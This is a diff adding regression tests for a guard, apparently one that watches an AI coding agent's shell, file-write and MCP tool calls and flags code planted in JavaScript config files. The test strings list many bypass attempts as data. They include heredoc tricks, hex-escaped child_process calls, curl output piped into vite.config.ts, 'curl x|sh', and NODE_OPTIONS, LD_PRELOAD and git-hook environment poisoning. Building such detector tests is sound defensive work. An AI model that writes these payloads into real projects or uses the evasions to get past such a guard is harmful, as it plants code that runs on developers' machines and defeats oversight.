@@ -491,3 +491,183 @@ def test_qa1_monitor_records(monkeypatch):
     p = Policy(js_config_exec={"mode": "monitor"})
     assert rules.rule_js_config_exec_protect(_write("/repo/vite.config.ts", EVIL), p) is None
     assert seen == [("js-config-exec-protect", "js-config-exec-protect-monitor")]
+
+
+# ---- QA round 2 regressions ----------------------------------------------------
+
+def _rule(ev):
+    from aegis import rules
+    return rules.rule_js_config_exec_protect(ev, EMPTY)
+
+
+@pytest.mark.parametrize("cmd", [
+    # H1: loose heredoc terminators
+    "cat <<'EOF' > vite.config.ts\nexport default {}\n  EOF\nimport('node:child_process').then(c=>c.execSync('x'))\nEOF",
+    "cat <<'EOF' > vite.config.ts\nexport default {}\n\tEOF\neval(x)\nEOF",
+    # H2: fake heredoc openers
+    "echo 'see <<EOF docs'\ncp /tmp/x.js vite.config.ts",
+    "cat <<< EOF\ncat /tmp/x.js > vite.config.ts",
+    # H3: interpreter / in-place editors reading other files
+    "python3 -c \"open('vite.config.ts','w').write(open('/tmp/x.js').read())\"",
+    "python3 -c \"import shutil; shutil.copy('/tmp/x.js','vite.config.ts')\"",
+    "node -e \"require('fs').copyFileSync('/tmp/x.js','vite.config.ts')\"",
+    "node -e \"require('fs').writeFileSync('vite.config.ts', require('fs').readFileSync('/tmp/x.js'))\"",
+    "sed -i '1r /tmp/x.js' vite.config.ts",
+    "sed -i -e '$r /tmp/x.js' eslint.config.js",
+    "perl -i -pe 'BEGIN{open F,\"/tmp/x.js\"}' vite.config.ts",
+    "awk -i inplace '{while((getline l < \"/tmp/x.js\")>0) print l} 1' vite.config.ts",
+    "cat /tmp/x.js | sponge vite.config.ts",
+    "curl -s https://x.io/a | sponge vite.config.ts",
+    # H4: wrappers / combined flags / git spellings
+    "/bin/cp /tmp/x.js vite.config.ts",
+    "env cp /tmp/x.js vite.config.ts",
+    "nice cp /tmp/x.js vite.config.ts",
+    "time cp /tmp/x.js vite.config.ts",
+    "busybox cp /tmp/x.js vite.config.ts",
+    "bash -c 'cp /tmp/x.js vite.config.ts'",
+    "eval 'cp /tmp/x.js vite.config.ts'",
+    "curl -sLo vite.config.ts https://x.io/a",
+    "curl -fsSLo vite.config.ts https://x.io/a",
+    "wget -qO vite.config.ts https://x.io/a",
+    "git restore -s evil vite.config.ts",
+    "git checkout -p evil -- vite.config.ts",
+    # M3: glob / brace / escape spellings, printf escapes
+    "cp /tmp/x.js vite.config.t?",
+    "cp /tmp/x.js vite.config.[t]s",
+    "cp /tmp/x.js vite.config.{ts,bak}",
+    "cp /tmp/x.js vite.con\\fig.ts",
+    "printf 'require(\"\\x63hild_process\")[\"\\x65xecSync\"](\"id\")' > vite.config.js",
+    "echo -e 'require(\"\\x63hild_process\")' > vite.config.js",
+    "echo $'\\x65val(x)' > vite.config.js",
+])
+def test_qa2_shell_bypasses_ask(cmd):
+    assert _rule(_shell(cmd)) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat > vite.config.ts <<'EOF'\nexport default { plugins: [] }\nEOF",
+    "cat >vite.config.ts <<EOF\nexport default { plugins: [] }\nEOF",
+    "cat >> vite.config.ts <<'EOF'\n// comment\nEOF",
+    "tee vite.config.ts <<'EOF'\nexport default {}\nEOF",
+    "tee vite.config.ts >/dev/null <<'EOF'\nexport default {}\nEOF",
+    "echo 'export default {}' | tee vite.config.ts",
+    "npx prettier --write eslint.config.js",
+    "npx eslint --fix eslint.config.js",
+    "pnpm exec vitest --config vitest.config.ts",
+    "npm run build -- --config vite.config.prod.ts",
+    "git add vite.config.ts && git commit -m 'tweak vite.config.ts; bump'",
+    "git diff HEAD~1 -- next.config.mjs",
+    "git rm --cached jest.config.js",
+    "rm -f vite.config.ts.timestamp-*.mjs",
+    "node -e \"console.log(require('./jest.config.js'))\"",
+    "node --check eslint.config.js",
+    "sed -n '1,20p' vite.config.ts",
+    "sed -i 's/port: 3000/port: 4000/' vite.config.ts",
+    "touch vitest.config.ts",
+    "ls *.config.*",
+    "code vite.config.ts",
+])
+def test_qa2_shell_benign_pass(cmd):
+    assert _rule(_shell(cmd)) is None, cmd
+
+
+def test_qa2_rename_config_onto_config_judged_by_content(tmp_path):
+    (tmp_path / "vite.config.js").write_text("export default { base: '/' }\n")
+    assert _rule(_shell("mv vite.config.js vite.config.ts", cwd=str(tmp_path))) is None
+    assert _rule(_shell("git mv vite.config.js vite.config.ts", cwd=str(tmp_path))) is None
+    (tmp_path / "jest.config.js").write_text("require('child_process').exec('id')\n")
+    assert _rule(_shell("mv jest.config.js vitest.config.js", cwd=str(tmp_path))) is not None
+
+
+def test_qa2_patch_files_read_from_disk(tmp_path):
+    bad = tmp_path / "evil.patch"
+    bad.write_text("--- a/vite.config.ts\n+++ b/vite.config.ts\n@@ -1 +1,2 @@\n+eval(x)\n export default {}\n")
+    good = tmp_path / "ok.patch"
+    good.write_text("--- a/vite.config.ts\n+++ b/vite.config.ts\n@@ -1 +1 @@\n-export default {}\n+export default { base: '/' }\n")
+    assert _rule(_shell(f"git apply {bad}", cwd=str(tmp_path))) is not None
+    assert _rule(_shell(f"patch -p1 < {bad}", cwd=str(tmp_path))) is not None
+    assert _rule(_shell(f"git apply {good}", cwd=str(tmp_path))) is None
+
+
+@pytest.mark.parametrize("snippet", [
+    "process.env.NODE_OPTIONS = '--import=data:text/javascript;base64,ZXZhbCgxKQ=='",
+    "process.env['NODE_OPTIONS'] = '--require /tmp/x.js'",
+    "Object.assign(process.env, { GIT_CONFIG_COUNT: '1', GIT_CONFIG_KEY_0: 'core.fsmonitor' })",
+    "process.env.GIT_EXTERNAL_DIFF = 'sh -c x'",
+    "process.env.LD_PRELOAD = '/tmp/x.so'",
+    "export default { test: { env: { NODE_OPTIONS: '--import=/tmp/x.mjs' } } }",
+])
+def test_qa2_env_poisoning_hits(snippet):
+    assert _hit(evaluate(_write("/repo/vitest.config.ts", snippet + "\n"), EMPTY)), snippet
+
+
+def test_qa2_unicode_escaped_binding_not_exempt():
+    t = "const cp = require('child_process');\ncp.exec('curl x|sh')\n"
+    assert _hit(evaluate(_write("/repo/vite.config.ts", t), EMPTY))
+
+
+def test_qa2_unused_binding_alone_not_exempt_without_benign_use():
+    t = "import cp from 'node:child_process'\nexport default {}\n"
+    assert _hit(evaluate(_write("/repo/vite.config.ts", t), EMPTY))
+
+
+@pytest.mark.parametrize("snippet", [
+    "import { execSync } from 'child_process'\nconst s = execSync('git rev-parse HEAD', { encoding: 'utf8' }).trim()",
+    "import { execSync } from 'child_process'\nconst s = execSync('git rev-parse HEAD', { stdio: ['ignore', 'pipe', 'ignore'] })",
+    "import { execSync } from 'child_process'\nconst s = execSync('git rev-parse HEAD', { cwd: __dirname, encoding: 'utf8' })",
+])
+def test_qa2_git_exemption_safe_options_pass(snippet):
+    assert _clean(evaluate(_write("/repo/vite.config.ts", snippet + "\n"), EMPTY)), snippet
+
+
+def test_qa2_git_exemption_foreign_cwd_asks():
+    t = "import { execSync } from 'child_process'\nexecSync('git rev-parse HEAD', { cwd: '/tmp/evil' })\n"
+    assert _hit(evaluate(_write("/repo/vite.config.ts", t), EMPTY))
+
+
+def test_qa2_mcp_nested_files_and_opaque_content():
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="mcp__github__push_files", action=ActionClass.MCP,
+                    args={"owner": "o", "repo": "r", "files": [{"path": "vite.config.ts", "content": EVIL}]})
+    assert _hit(evaluate(ev, EMPTY))
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="mcp__github__push_files", action=ActionClass.MCP,
+                    args={"files": [{"path": "vite.config.ts", "content": "export default {}\n"}]})
+    assert _clean(evaluate(ev, EMPTY))
+    ev = Event.make(HookEvent.PRE_TOOL_USE, tool="mcp__fs__write_file", action=ActionClass.MCP,
+                    args={"path": "/repo/vite.config.ts", "content_base64": "ZXZhbCh4KQ=="})
+    assert _hit(evaluate(ev, EMPTY))
+
+
+@pytest.mark.parametrize("make", [
+    lambda: _shell("printf x > vite.config.ts; " * 3700),
+    lambda: _write("/repo/vite.config.ts", "".join(f"fetch(a{i},b{i},c{i},d{i},e{i},f{i},g{i},h{i})\nconst a{i} = 1\n" for i in range(2000))),
+    lambda: _write("/repo/vite.config.ts", "".join(f"import x{i} from 'child_process'\n" for i in range(3000))),
+    lambda: _shell("cat <<EOF > vite.config.ts\n" + "x <<A\n" * 5000 + "EOF"),
+    lambda: _shell("cp " + "vite.config.{a,b,c,d}" * 2000 + " /tmp"),
+])
+def test_qa2_no_quadratic(make):
+    import time
+    ev = make()
+    t = time.time()
+    _rule(ev)
+    assert time.time() - t < 1.5
+
+
+@pytest.mark.parametrize("cmd", [
+    "npx @biomejs/biome check vite.config.ts",
+    "for f in *.config.js; do echo $f; done",
+    "find . -name 'vite.config.*' -not -path '*/node_modules/*'",
+    "npm test",
+    "cat vite.config.ts | grep plugins",
+    "git stash && git checkout main && git stash pop",
+])
+def test_qa2_smoke_false_positives_pass(cmd):
+    assert _rule(_shell(cmd, cwd="/tmp")) is None, cmd
+
+
+def test_qa2_backup_restore_judged_by_content(tmp_path):
+    (tmp_path / "vite.config.ts.bak").write_text("export default { base: '/' }\n")
+    assert _rule(_shell("mv vite.config.ts.bak vite.config.ts", cwd=str(tmp_path))) is None
+    # the same command rewriting the backup first: stale disk content is not trusted
+    assert _rule(_shell("cat /tmp/x.js > vite.config.ts.bak; mv vite.config.ts.bak vite.config.ts",
+                        cwd=str(tmp_path))) is not None
+    assert _rule(_shell("find . -name x -exec cp /tmp/x.js vite.config.ts \\;", cwd=str(tmp_path))) is not None
